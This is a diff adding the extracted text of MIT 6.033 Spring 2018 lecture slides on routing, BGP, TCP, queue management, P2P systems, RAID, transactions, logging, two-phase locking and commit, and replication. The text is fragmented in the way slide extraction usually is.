@@ -1,0 +1,2325 @@
+######## 6.033 LECTURE 9
+6.033 Spring 2018
+Lecture #9
+• Link-state Routing
+• Distance-vector Routing
+Internet of Problems
+How do we route (and address)
+scalably, while dealing with
+issues of policy and economy?
+How do we transport data
+varying application demands?
+How do we adapt new
+applications and technologies
+to an inflexible architecture?
+goal of a routing protocol: allow each switch to
+know, for every node dst in the network, a
+minimum-cost route to dst
+goal of a routing protocol: build a routing table at
+each switch, such that routing_table[dst]
+contains a minimum-cost route to dst
+A
+B
+A’s routing table
+routing_table[A] = self ; 0
+routing_table[B] = A->B ; 4
+routing_table[C] = A->C ; 2
+routing_table[D] = A->C ; 4
+C
+D
+Distributed Routing
+1. Nodes learn about
+their neighbors via the
+HELLO protocol
+2. Nodes learn about
+other reachable nodes
+via advertisements
+3. Nodes determine the
+minimum-cost routes (of
+the routes they know about)
+All of these steps happen periodically, which allows the
+routing protocol to detect and respond to failures
+Link-state Routing
+disseminate topology information so that nodes can run a
+shortest-path algorithm
+A node’s advertisements contain
+a list of its neighbors and its link
+costs to those nodes
+A node effectively sends
+advertisements to every other
+node (via flooding)
+From A: [(B,19),(C,7)]
+From B: [(A,19),(C,11),(D,4)]
+From C: [(A,7),(B,11),(D,15),(E,5)]
+From D: [(B,4),(C,15),(E,13)]
+From E: [(C,5),(D,13)]
+E
+A: Self, 0
+B: A->B, 19
+C: A->C, 7
+D: A->C, 22
+E: A->C, 12
+B: A->C, 18
+Because advertisements are flooded, link-state routing
+performs well when there are failures. However, the overhead
+of flooding limits scale
+Distance-vector Routing
+disseminate information about the current costs to each node,
+rather than the actual topology
+From A: [(A,0),(B,19),(C,7)]
+a list of all the nodes it knows
+about and its current costs to
+those nodes
+A node sends advertisements only
+to its neighbors
+From B: [(A,19),(B,0),(C,11),(D,4)]
+From C: [(A,7),(B,11),(C,0),(D,15),(E,5)]
+From E: [(C,5),(D,13),(E,0)]
+From D: [(B,4),(C,15),(D,0),(E,13)]
+A: B->C, 18
+A: D->C, 22
+B: Self, 0
+B: D->B, 4
+C: B->C, 11
+C: D->C, 15
+D: B->D, 4
+D: Self, 0
+E: B->C, 16
+E: D->E, 13
+A: C->A, 7
+B: C->B, 11
+A: E->C, 12
+C: Self, 0
+B: E->C, 16
+D: C->D, 15
+C: E->C, 5
+E: C->E, 5
+D: E->D, 13
+E: Self, 0
+INFINITY
+A sends advertisements at t=0, 10, 20,..; B sends advertisements at t=5, 15, 25,..
+A: B->A, 1
+B: A->B, 1
+C: A->B, 2
+C: B->C, 1
+C: None, inf
+C: B->A, 3 (2+1)
+C: A->B, 4
+C: B->A, 3
+C: B->A, 5
+t=9: B<->C fails
+t=10: B receives the following
+advertisement from A:
+[(A,0),(B,1),(C,2)]
+t=15: A receives the following
+advertisement from B:
+[(A,1),(B,0),(C,3)]
+t=20: B receives the following
+[(A,0),(B,1),(C,4)]
+continues until both costs to C are INFINITY
+Split Horizon
+[(A,0)]
+[(B,0),(C,inf)]
+split horizon takes care of this particular case
+Split-horizon
+Don’t send advertisements about a route to the node providing the route
+C: D->B, 2
+B<->C fails
+B’s advertisement to A
+gets lost
+(so A makes no changes)
+A advertises about C to D
+C: D->A, 3
+(not to B because of split
+horizon)
+C: B->D, 4
+D advertises about C to B
+C: A->B, 5
+B advertises about C to A
+continues until all costs to C are INFINITY
+problem: neither distance-vector nor
+link-state routing will scale to the size
+of the Internet
+•
+Link-state routing works by disseminating full topology
+information to all nodes. It’s quite robust to failures, but
+the overhead of flooding limits its scale.
+Distance-vector routing works by disseminating
+information about the cost of the actual routes. It has less
+overhead, but is not as robust to failures; the way in which
+it handles failures limits its scale.
+Neither of these protocols is appropriate for routing
+across the entire Internet. Link-state routing works well for
+MIT-sized networks, but we still need a means to route
+outside of MIT.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 10
+6.033 Spring 2018
+Lecture #10
+• Scalable Routing
+• Policy Routing
+• BGP
+Internet of Problems
+How do we route (and address)
+scalably, while dealing with
+issues of policy and economy?
+How do we transport data
+varying application demands?
+How do we adapt new
+applications and technologies
+to an inflexible architecture?
+BGP
+Distributed Routing
+1. Nodes learn about
+their neighbors via the
+HELLO protocol
+2. Nodes learn about
+other reachable nodes
+via advertisements
+3. Nodes determine the
+minimum-cost routes (of
+the routes they know about)
+problem: neither distance-vector nor
+link-state routing will scale to the size
+of the Internet
+Scalable Routing
+1. path-vector routing: advertisements
+include the path, to better detect
+routing loops
+2. hierarchy of routing: route between
+ASes, and then within an AS
+3. topological addressing: assign
+18.0.0.0, … ,18.0.0.255
+addresses in contiguous blocks to
+18.0.0.0/24
+make advertisements smaller
+[(A, 2, <B, A>)]
+problem: ASes also need a means to
+implement policy
+Common AS Relationships
+customer/provider (“transit”)
+customer pays provider for transit
+!
+peers
+peers allow (free*) mutual access to
+each other’s customers
+*as long as the amount of traffic in each direction is roughly
+equal
+Export Policies
+goal: make money
+providers tell everyone
+about themselves their
+customers, and tell their
+customers about everyone
+peers tell each other
+about their customers
+i can reach
+Import Policies
+customer > peer > provider
+(and then a variety of other attributes when this rule isn’t
+sufficient)
+does BGP scale?
+•
+To route on the Internet means to route at an enormous
+scale. We deal with scale via three techniques: path-
+vector routing, a hierarchy of routing, and topological
+addressing.
+BGP provides a means for autonomous systems to do
+policy routing. While the protocol is simple, how it works
+in practice is enormously complex due to competing
+economic interests, among other things.
+Though BGP works on the Internet today, its ability (or
+inability) to scale is becoming a concern as the Internet
+continues to grow.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 11
+6.033 Spring 2018
+Lecture #11
+• Reliable Transport
+• Window-based Congestion Control
+How do we route (and address)
+scalably, while dealing with
+issues of policy and economy?
+How do we transport data
+varying application demands?
+How do we adapt new
+applications and technologies
+to an inflexible architecture?
+Internet of Problems
+BGP
+TCP
+Reliable Transport
+Sending
+Application
+Receiving
+unreliable network
+Reliable
+Sender
+Receiver
+each byte of data is
+delivered exactly
+once and in-order
+sender
+receiver
+timeout
+X
+W = 5
+notice that (in this
+example) the timeout
+expired before the
+sender got an ACK
+indicating that 7 had
+been received
+question: what is the correct value for W?
+too small →underutilized network
+too large →congestion
+question: how can a single reliable sender, using a
+sliding-window protocol, set its window size to maximize
+utilization — but prevent congestion and unfairness —
+given that there are many other end points using the
+network, all with different, changing demands?
+AIMD
+R1
+(S1’s sending rate)
+R2
+(S2’s sending rate)
+efficiency
+(utilization)
+R1 + R2 = B
+B
+under-utilization
+congestion
+the network is fully utilized
+when the bottleneck link is “full”
+fairness
+the network is fair when S1 and
+S2 are sending at the same rate
+R1 = R2
+S1 is sending more than S2
+S2 is sending more than S1
+eventually, R1 and R2 will come to oscillate around the fixed point
+AIMD + Slow Start
+something has
+happened to
+packet 7
+in practice, if a single packet is lost, the three “dup”
+ACKs will be received before the RTO for that packet
+expires
+retransmission due
+to timeout
+•
+TCP provides reliable transport along with congestion
+control: senders increase their window additively until
+they experience loss, and then back off multiplicatively.
+Senders also use slow-start and fast-retransmit/fast-
+recovery to quickly increase the window and recover from
+loss.
+TCP has been a massive success, but senders don’t
+react to congestion until queues are already full.  Is
+there a better way?
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 12
+6.033 Spring 2018
+Lecture #12
+• In-network resource management
+• Queue management schemes
+• Traffic differentiation
+How do we route (and address)
+scalably, while dealing with
+issues of policy and economy?
+How do we transport data
+varying application demands?
+How do we adapt new
+applications and technologies
+to an inflexible architecture?
+Internet of Problems
+BGP
+TCP,
+in-network
+resource management
+problem: TCP reacts to drops, and packets
+aren’t dropped until queues are full
+Queue Management
+given a queue, when do we drop packets?
+1. droptail
+drop packets only when the queue is full. simple, but
+leads to high delays and synchronizes flows.
+2. RED
+drop packets before the queue is full
+average queue size
+drop probability
+qmin
+qmax
+never drop
+always drop
+drop more frequently
+as queue size
+increases
+pmax
+drop packets before the queue is full: with increasing
+probability as the queue grows. prevents queue lengths
+from oscillating, decreases delay, flows don’t
+synchronize
+given a queue, when do we drop (or mark) packets?
+2. RED (drops) / ECN (marks)
+drop (or mark) packets before the queue is full: with
+increasing probability as the queue grows. prevents
+queue lengths from oscillating, decreases delay, flows
+don’t synchronize, but complex and hard to pick
+parameters
+what if we want to give latency
+guarantees to certain types of
+traffic?
+(or at least try to prioritize latency-sensitive traffic)
+Delay-based Scheduling
+how could we give latency guarantees for some traffic?
+1. priority queueing
+put latency-sensitive traffic in its own queue and serve
+that queue first (can extend this idea to multiple
+queues/types of traffic).
+that queue first. does not prevent the latency-sensitive
+traffic from “starving out” the other traffic (in other
+queues).
+what if we want to allocate different
+amounts of bandwidth to different
+types of traffic?
+1. round-robin
+can’t handle variable packet sizes (and in its most basic
+form doesn’t allow us to weight traffic differently)
+2. weighted round-robin
+can set weights and deal with variable packet
+sizes
+Bandwidth-based Scheduling
+how can we allocate a specific amount of network bandwidth to some traffic?
+in each round:
+for each queue q:
+q.norm = q.weight / q.mean_packet_size
+min = min of q.norm’s over all flows
+q.n_packets = q.norm / min
+send q.n_packets from queue q
+Weighted Round Robin
+sizes, but needs to know mean packet sizes
+3. deficit round-robin
+q.credit += q.quantum
+while q.credit >= size of next packet p:
+q.credit -= size of p
+send p
+Deficit Round Robin
+doesn’t need mean packet sizes.  near-perfect
+fairness and low packet processing overhead
+can solve this problem by doing
+something similar to bandwidth-based
+scheduling across the two queues
+In-network Resource Management
+Queue
+Management
+Delay-based
+Scheduling
+Bandwidth-based
+DropTail
+RED
+ECN
+Priority Queueing
+Round-robin
+Weighted Round-robin
+Deficit Round-robin
+switches can signal
+congestion before
+queues are full
+switches can prioritize
+latency-sensitive traffic
+switches can enforce
+(weighted) fairness among
+different types of traffic
+in-network resource management:
+a good idea?
+•
+Active queue management schemes, such as RED or
+ECN, drop or mark packets before a queue is full, in
+hopes of getting TCP senders to react earlier to
+congestion.  They are difficult to get to work on the
+Internet-at-large, but the ideas can be useful in other
+types of networks.
+Traffic differentiation requires a scheduling discipline,
+such as weighted round robin or deficit round robin.
+The goal of these schemes is to give weighted fairness in
+the face of variable packet sizes while having low
+processing overhead
+Both of these are examples of in-network resource
+management
+MIT OpenCourseWare
+https://ocw.mit.edu
+.&omputeU6\stem(QJiQeeUiQJ
+Spring 201
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 13
+6.033 Spring 2018
+Lecture #13
+• New Technologies on the Internet
+• File-sharing (BitTorrent, DHTs)
+• VoIP (Skype)
+• Video Streaming
+Internet of Problems
+How do we route (and address)
+scalably, while dealing with
+issues of policy and economy?
+How do we transport data
+varying application demands?
+How do we adapt new
+applications and technologies
+to an inﬂexible architecture?
+BGP
+TCP,
+in-network
+resource management
+P2P Networks,
+CDNs
+(and more)
+File-sharing Techniques
+client-server
+P2P
+scalability increases
+(in theory)
+problem: how do we incentivize
+peers in a P2P network to upload?
+Discovering the P2P Network
+(the “swarm”)
+peer
+tracker
+130.136.254.21
+130.136.254.22
+171.66.3.182
+128.31.1.11
+128.83.122.180
+128.232.103.202
+155.98.35.4
+...
+neighbors
+seeders
+Incentivizing Peers to Upload
+round t
+round t+1
+problem: the tracker is a central
+point of failure
+in practice, most BitTorrent clients are trackerless.
+The list of peers is stored (and replicated) across
+multiple machines in a distributed data structure
+VoIP
+(Voice over IP)
+A
+src: A
+dst: ?
+N1
+N2
+S
+problem: S’s IP is private
+(can’t route to it, and can’t ﬁgure
+out that it’s “behind” N2)
+N1 will keep some state
+mapping a connection
+on this port back to A
+dst: N2
+src: N1
+skype provides a directory,
+so assume we can get N2’s IP
+problem: N2 has no idea who
+this packet is meant for
+P
+solution: A and S route their communication through P
+(who has a public IP)
+Video-streaming Techniques?
+• P2P Networks are, in theory, inﬁnitely scalable.  They can
+improve performance for some applications, and provide
+a way to overcome certain aspects of the Internet’s
+architecture.  Incentivizing peers to behave is an
+important problem.
+• CDNs don’t scale in the same way that P2P networks do,
+but are more appropriate for some applications, and
+provide some features that a P2P network can’t (more on
+that in Thursday’s recitation).
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 14
+6.033 Spring 2018
+Lecture #14
+• Reliability via Replication
+• General approach to building fault-tolerance systems
+• Single-disk failures: RAID
+How to Design Fault-tolerant
+Systems in Three Easy Steps
+1. identify all possible faults
+2. detect and contain the faults
+3. handle the fault
+quantifying reliability
+dealing with disk failures
+700,000 hours ≈ 80 years
+© Seagate Technology LLC. All rights reserved. This content is excluded from our Creative Commons license. For more
+information, see https://ocw.mit.edu/help/faq-fair-use.
+RAID 1 (mirroring)
+!
+"
+can recover from single-disk failure
+requires 2N disks
+RAID 4 (dedicated parity disk)
+xxx
+sector i of the parity disk
+xor
+is the xor of sector i
+…
+from all data disks
+parity
+data disks
+disk
+! can recover from single-disk failure
+! requires N+1 disks (not 2N)
+! performance benefits if you stripe a
+single file across multiple data disks
+" all writes hit the parity disk
+RAID 5 (spread out the parity)
+! writes are spread across disks
+•
+Systems have faults. We have to take them into account
+and build reliable, fault-tolerant systems. Reliability
+always comes at a cost — there are tradeoffs between
+reliability and monetary cost, reliability and simplicity, etc.
+Our main tool for improving reliability is redundancy.
+One form of redundancy is replication, which can be
+used to combat many things including disk failures
+(important, because disk failures mean lost data).
+RAID replicates data across disks in a smart way: RAID 5
+protects against single-disk failures while maintaining
+good performance.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 15
+6.033 Spring 2018
+Lecture #15
+• When replication fails us
+• Atomicity via shadow copies
+• Isolation
+• Transactions
+high-level goal: build reliable
+systems from unreliable components
+this is difficult because reasoning about failures
+is difficult. we need some abstractions that will
+let us simplify.
+atomicity
+an action is atomic if it happens completely or
+not at all. if we can guarantee atomicity, it will
+be much easier to reason about failures
+transfer (bank, account_a, account_b, amount):
+bank[account_a] = bank[account_a] - amount
+crash! !
+bank[account_b] = bank[account_b] + amount
+problem: account_a lost amount dollars, but
+account_b didn’t gain amount dollars
+solution: make this action atomic. ensure that
+we complete both steps or neither step.
+quest for atomicity: attempt 1
+transfer (bank_file, account_a, account_b, amount):
+bank = read_accounts(bank_file)
+bank[account_a] = bank[account_a] - amount crash! !
+write_accounts(bank_file)
+problem: a crash during write_accounts
+leaves bank_file in an intermediate state
+quest for atomicity: attempt 2
+(shadow copies)
+write_accounts(tmp_file)
+rename(tmp_file, bank_file)
+problem: a crash during rename potentially
+solution: make rename atomic
+quest for atomicity: making rename atomic
+directory entries
+filename “bank_file” -> inode 1
+filename “tmp_file” -> inode 2
+inode 1: // old data
+inode 2: // new data
+data blocks: [..]
+data blocks:
+[..]
+refcount: 1
+rename(tmp_file, orig_file):
+// point bank_file’s dirent at inode 2
+// delete tmp_file’s dirent
+// remove refcount on inode 1
+filename “bank_file” -> inode 2
+tmp_inode = lookup(tmp_file)
+// = 2
+orig_inode = lookup(orig_file) // = 1
+orig_file dirent = tmp_inode
+remove tmp_file dirent
+refcount: 0
+decref(orig_inode)
+rename didn’t happen
+rename happened,
+but refcounts are wrong
+filename “bank_file” -> inode ?
+crash during this line seems bad..
+remove tmp_file direntbut is okay because single-sector writes
+are themselves atomic
+incref(tmp_inode)
+problem: this is a mess,
+and is still incorrect
+decref(tmp_inode)
+solution: recover from failure
+(clean things up)
+recover(disk):
+for inode in disk.inodes:
+inode.refcount = find_all_refs(disk.root_dir, inode)
+if exists(“tmp_file”):
+unlink(“tmp_file”)
+(first abstraction)
+not quite solved; shadow copies perform poorly
+even for a single user and a single file, and we
+haven’t even talked about concurrency
+isolation
+(second abstraction)
+if we guarantee isolation, then two actions A1
+and A2 will appear to have run serially even if
+they were executed concurrently
+(i.e., A1 before A2, or vice versa)
+transactions: provide atomicity and
+Transaction 1
+Transaction 2
+begin
+transfer(A, B, 20)
+transfer(B, C, 5)
+withdraw(B, 10)
+deposit(A, 5)
+end
+atomicity: each transaction will appear to have run to
+completion, or not at all
+isolation: when multiple transactions are run
+concurrently, it will appear as if they were run
+sequentially (serially)
+atomicity and isolation — and thus,
+transactions — make it easier to reason
+about failures (and concurrency)
+acquire(lock)
+write_accounts(“tmp_file”)
+rename(“tmp_file”, bank_file)
+release(lock)
+couldn’t we just put locks around
+everything?
+(isn’t that what locks are for?)
+this particular strategy will perform poorly
+(would force a single transfer at a time)
+locks sometimes require global reasoning,
+which is messy
+eventually, we’ll incorporate locks, but in a systematic way
+goal: to implement transactions,
+which provide atomicity and isolation,
+while not hindering performance
+shadow copies. work, but perform
+poorly and don’t allow for concurrency
+?
+(coarse-grained locks perform poorly,
+finer-grained locks are difficult to
+reason about)
+eventually, we also want transaction-based systems to
+be distributed: to run across multiple machines
+•
+Transactions provide atomicity and isolation, both of
+which make it easier for us to reason about failures
+because we don’t have to deal with intermediate states.
+Shadow copies are one way to achieve atomicity. The
+work, but perform poorly: require copying an entire file
+even for small changes, and don’t allow for concurrency.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 16
+6.033 Spring 2018
+Lecture #16
+• Atomicity via Write-ahead logging
+goal: build reliable systems from unreliable components
+the abstraction that makes that easier is
+transactions, which provide atomicity and
+isolation, while not hindering performance
+shadow copies (simple, poor
+atomicity
+performance)
+?
+isolation
+eventually, we also want transaction-based systems to
+be distributed: to run across multiple machines
+performance) or logs (better
+performance, a bit more complex)
+transfer(bankfile, account_a, account_b, amount):
+bank = read_accounts(bankfile)
+bank[account_a] = bank[account_a] – amount
+bank[account_b] = bank[account_b] + amount
+write_accounts(tmp_bankfile)
+rename(tmp_bankfile, bankfile)
+using shadow copies to abort on error
+if bank[account_a] < 0:
+print "Not enough funds"
+else:
+write_accounts("tmp_bankfile")
+with transaction syntax
+transfer(account_a, account_b, amount):
+begin
+write(account_a, read(account_a) - amount)
+write(account_b, read(account_b) + amount)
+if read(account_a) < 0: // not enough funds
+abort
+commit
+// T1
+A = 100
+B = 50
+// A=100; B=50
+// T2
+A = A-20
+B = B+20
+// A=80; B=70
+// T3
+A = A+30
+crash! !
+problem: after crash, A=110,
+but T3 never committed
+we need a way to revert to
+A’s previous committed value
++--------+--------+--------+--------+--------+--------+--------+
+TID | T1
+| T1
+|
+T1
+| T2
+T2
+| T3
+| UPDATE | UPDATE | COMMIT | UPDATE | UPDATE | COMMIT | UPDATE |
+OLD | A=0
+| B=0
+| A=100 | B=50
+| A=80
+NEW | A=100 | B=50
+| B=70
+| A=110 |
+read(log, var):
+commits = {}
+// scan backwards
+for record r in log[len(log) - 1] .. log[0]:
+// keep track of commits
+if r.type == commit:
+commits.add(r.tid)
+// find var’s last committed value
+if r.type == update and
+r.tid in commits and
+r.var == var:
+return r.new_value
++--------+--------+--------+
+| UPDATE | UPDATE | COMMIT |
+commits = {T1}
++--------+--------+--------+--------+
+| UPDATE | UPDATE | COMMIT | UPDATE |
+| A=100 |
+A = A-30
+(r.tid in commits or r.tid == current_tid) and
+after a crash, the log is
+still correct; uncommitted
+updates will not be read
+performance?
+problem: reads are slow
+cell storage
+A 110
+B 70
+(on disk)
+read(var):
+return cell_read(var)
+write(var, value) :
+log.append(current_tid, update, var, read(var), value)
+cell_write(var, value)
+recover(log):
+for record r in log[len(log)-1] .. log[0]:
+if r.type == update and r.tid not in commits:
+cell_write(r.var, r.old_val) // undo
+A 80
+B
+commits = {T2}
+commits = {T2, T1}
+TID |  T1
+|  T1
+|   T1
+|  T2
+|   T2
+|  T3
+OLD | A=0    | B=0    |        | A=100  | B=50   |        | A=80   |
+NEW | A=100  | B=50   |
+| A=80   | B=70   |        | A=110  |
+write(var, value):
+| A=80   | B=70   |
+| A=110  |
+problem: read performance is now
+great, but writes got (a little bit)
+slower and recovery got (a lot) slower
+| A=80  |
+cache
+(memory)
+if var in cache:
+return cache[var]
+// may evict others from cache to cell storage
+cache[var] = cell_read(var)
+cache[var] = value
+flush(): // called “occasionally”
+cell write(var, cache[var]) for each var
+A 100
+suppose we flushed the cache after T1 committed,
+but have not flushed it since then
+| A=100
+| B=50
+B 50
+all other updates were committed; B’s value won’t
+ever be changed
+for record r in log[0] .. log[len(log)-1]:
+if r.type == update and r.tid in commits:
+cell_write(r.var, r.new_value) // redo
+problem: recovery is still slow
+solution: write checkpoints and
+truncate the log
+•
+(Write-ahead) logs provide atomicity with better
+performance than shadow copies.  The primary benefit is
+making small appends for each update, rather than
+copying and entire file over for every change.
+Cell storage is used with the log to improve read-
+performance, and caches and truncation can be used to
+improve write- and recovery-performance.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 17
+6.033 Spring 2018
+Lecture #17
+• Isolation
+• Conflict serializability
+• Conflict graphs
+• Two-phase locking
+goal: build reliable systems from unreliable components
+the abstraction that makes that easier is
+transactions, which provide atomicity and
+isolation, while not hindering performance
+shadow copies (simple, poor
+performance) or logs (better
+atomicity
+performance, a bit more complex)
+?
+isolation
+eventually, we also want transaction-based systems to
+be distributed: to run across multiple machines
+two-phase locking
+goal: run transactions T1, T2, .., TN concurrently, and
+have it “appear” as if they ran sequentially
+T1
+T2
+begin
+read(x)
+write(x, 20)
+tmp = read(y)
+write(y, 30)
+write(y, tmp+10)
+commit
+naive approach: actually run them sequentially, via
+(perhaps) a single global lock
+what does this even mean?
+write(y, tmp+10) commit
+T2: write(x, 20)
+T1: read(x)
+T2: write(y, 30)
+T1: tmp = read(y)
+T1: write(y, tmp+10)
+at end:
+x=20, y=40
+possible sequential schedules
+T1 -> T2: x=20, y=30
+T2 -> T1: x=20, y=40
+x=20, y=10
+(assume x, y initialized to zero)
+T1: read(x) // x=0
+T1: tmp = read(y) // y=30
+In the second schedule, T1 reads x=0 and y=30; those two
+reads together aren’t possible in a sequential schedule.
+is that okay?
+it depends.
+there are many ways for multiple transactions to
+“appear” to have been run in sequence; we say
+there are different notions of serializability. what
+type of serializability you want depends on what your
+application needs.
+conflicts
+two operations conflict if they operate on the same
+object and at least one of them is a write.
+T1.1 read(x)
+T2.1 write(x, 20)
+T1.2 tmp = read(y)
+T2.2 write(y, 30)
+T1.3 write(y, tmp+10)
+T1.1 read(x) and T2.1 write(x, 20)
+T1.2 tmp = read(y) and T2.2 write(y, 30)
+T1.3 write(y,
+and T2.2 write(y, 30)
+tmp+10)
+in any schedule, two conflicting operations A and B will
+have an order: either A is executed before B, or B is
+executed before A. we’ll call this the order of the conflict
+(in that schedule).
+T1.1 read(x) -> T2.1 write(x, 20)
+T1.2 tmp = read(y) -> T2.2 write(y, 30)
+-> T2.2 write(y, 30)
+if we execute T1 before T2, within any conflict, T1’s
+operation will occur first
+T1.1 read(x) <-
+T1.2 tmp = read(y) <-
+<-
+if we execute T2 before T1, within any conflict, T2’s
+conflict serializability
+a schedule is conflict serializable if the order of all of its
+conflicts is the same as the order of the conflicts in some
+sequential schedule.
+a schedule is conflict serializable if the order of all of
+its conflicts is the same as the order of the conflicts in
+T1.1, T2.1
+some sequential schedule.
+T1.2, T2.2
+(here, that means we will see one transaction’s — T1’s or T2’s —
+T1.3, T2.2
+operation occurring first in each conflict)
+T2.1: write(x, 20)
+T1.1: read(x)
+T2.2: write(y, 30)
+T1.2: tmp = read(y)
+T1.3: write(y, tmp+10)
+T2.1 -> T1.1
+T1.1 -> T2.1
+T2.2 -> T1.2
+T2.2 -> T1.3
+conflict graph
+edge from Ti to Tj iff Ti and Tj have a conflict between
+them and the first step in the conflict occurs in Ti
+a schedule is conflict serializable iff it has an acyclic
+problem: how do we generate schedules that are
+conflict serializable? generate all possible
+schedules and check their conflict graphs?
+solution: two-phase locking (2PL)
+1. each shared variable has a lock
+2. before any operation on a variable,
+the transaction must acquire the
+corresponding lock
+3. after a transaction releases a lock,
+it may not acquire any other locks
+we will usually release locks after commit or abort,
+which is technically strict two-phase locking
+2PL produces a conflict-serializable schedule
+(equivalently, 2PL produces a conflict graph without a cycle)
+proof: suppose not. then a cycle exists in the conflict graph
+x1 T2
+x2 T3
+x3
+…
+xk-1 Tk
+to cause the conflict, each pair of
+conflicting transactions must have some
+shared variable that they conflict on
+xk
+T1 acquires
+T2 acquires
+x1.lock
+in the schedule, each pair of transactions
+needs to acquire a lock on their shared
+variable
+T3 acquires
+x2.lock
+in order for the schedule to progress,
+T1 must have released its lock on x1
+before T2 acquired it
+Tk acquires xk.lock
+T1 acquires xk.lock
+T1 releases
+Tk acquires
+xk.lock
+contradiction: this is not a valid 2PL
+schedule
+acquire(x.lock)
+acquire(y.lock)
+read(y)
+release(y.lock)
+release(x.lock)
+problem: 2PL can result in deadlock
+“solution”: global
+ordering on locks
+better solution: take advantage of
+atomicity and abort one of the transactions!
+performance improvement: allow concurrent
+reads with reader- and writer-locks
+acquire(x.reader_lock)
+acquire(y.writer_lock)
+write(y)
+release(y.writer_lock)
+release(x.reader_lock)
+multiple transactions can hold reader locks for the same variable
+at once. a transaction can only hold a writer lock for a variable if
+there are no other locks held for that variable
+•
+Different types of serializability allow us to specify
+precisely what we want when we run transactions in
+parallel. Conflict-serializability is common in practice.
+Two-phase locking allows us to generate conflict
+serializable schedules. We can improve its performance
+by allowing concurrent reads via reader- and writer-locks.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 18
+6.033 Spring 2018
+Lecture #18
+• Distributed transactions
+• Multi-site atomicity
+• Two-phase commit
+goal: build reliable systems from unreliable components
+the abstraction that makes that easier is
+transactions, which provide atomicity and
+isolation, while not hindering performance
+shadow copies (simple, poor
+performance) or logs (better
+atomicity
+performance, a bit more complex)
+two-phase locking
+isolation
+eventually, we also want transaction-based systems to
+be distributed: to run across multiple machines
+client
+coordinator
+A-M server
+begin
+ok
+A-amount
+B+amount
+commit
+N-Z server
+Z+amount
+X
+problem: one server committed, the other did not
+goal: develop a protocol that can
+provide multi-site atomicity in the
+face of all sorts of failures
+(message loss, message reordering, worker
+failure, coordinator failure)
+message failures solved with
+reliable transport protocol
+(sequence numbers + ACKs)
+assume all parts of the
+transactions prior to
+commit have happened
+prepare
+two-phase commit: nodes agree that
+they’re ready to commit before committing
+timeout; resend
+failure: lost prepare
+thanks to sequence
+numbers, A-M will ACK
+this message but not
+re-process it
+failure: lost ACK for prepare
+failure: worker failure while preparing
+abort
+!
+failure: worker failure during prepare
+tx?
+failure: lost commit message
+failure: lost ACK for commit message
+failure: worker failure during commit
+if workers fail after the commit point, we
+cannot abort the transaction.  workers
+must be able to recover into a prepared
+state
+workers write PREPARE records once prepared.  the
+recovery process — reading through the log — will
+indicate which transactions are prepared but not
+committed
+failure: coordinator failure during prepare
+coordinator recovers
+failure: coordinator failure during commit
+problem: in our example, when workers
+fail, some of the data (e.g., accounts A-M)
+is completely unavailable
+solution: replicate data
+but! how will we keep multiple copies of
+the data consistent?  what type of
+consistency do we want?
+•
+Two-phase commit allows us to achieve multi-site
+atomicity: transactions remain atomic even when they
+require communication with multiple machine.
+In two-phase commit, failures prior to the commit point
+can be aborted.  If workers (or the coordinator) fail after
+the commit point, they recover into the prepared state,
+and complete the transaction.
+Our remaining issue deals with availability and replication:
+we will replicate data across sites to improve availability,
+but must deal with keeping multiple copies of the data
+consistent.
+MIT OpenCourseWare
+https://ocw.mit.edu
+6.033 Computer System Engineering
+Spring 2018
+For information about citing these materials or our Terms of Use, visit: https://ocw.mit.edu/terms.
+
+######## 6.033 LECTURE 19
+6.033 Spring 2018
+Lecture #19
+• Distributed transactions
+• Availability
+• Replicated State Machines
+goal: build reliable systems from unreliable components
+the abstraction that makes that easier is
+transactions, which provide atomicity and
+isolation, while not hindering performance
+shadow copies (simple, poor
+performance) or logs (better
+atomicity
+performance, a bit more complex)
+two-phase locking
+isolation
+we also want transaction-based systems to be
+distributed — to run across multiple machines — and
+to remain available even through failures
+C1 write1(X)
+S1
+C2 write2(X)
+S2
+(replica of S1)
+problem: replica servers can become inconsistent
+if primary fails, C switches to backup
+(primary)
+primary chooses order
+(C knows how to contact backup servers)
+of operations, decides
+C
+all non-deterministic
+values
+primary ACKs coordinator
+only after it’s sure that S2
+backup has all updates
+(backup)
+attempt: coordinators communicate with primary
+servers, who communicate with backup servers
+(dead)
+!
+S1!
+multiple coordinators + the network = problems
+C1
+C2
+network partition
+(backup, but
+primary for C2)
+C1 and C2 are using different primaries;
+S1 and S2 are no longer consistent
+VS
+use a view server, which determines which replica is
+the primary
+1: S1, S2
+view server keeps a
+table that maintains a
+sequence of views
+primary
+backup
+view server alerts
+primary/backups about
+their roles
+primary sends updates
+to, gets ACKs from
+backup (as before)
+primary?
+coordinators make
+requests to view server
+to find out who is
+coordinators contact
+primary (as before)
+primary/backup(s) ping
+view server so that it
+can discover failures
+handling primary failure
+lack of pings indicates
+to VS that S1 is down
+"
+2: S2, -­
+2: S2, --
+due to partition
+ppose a partition keeps S1 from communicating with the view ser
+(presumed dead)
+network p
+VS makes S2 primary
+artition
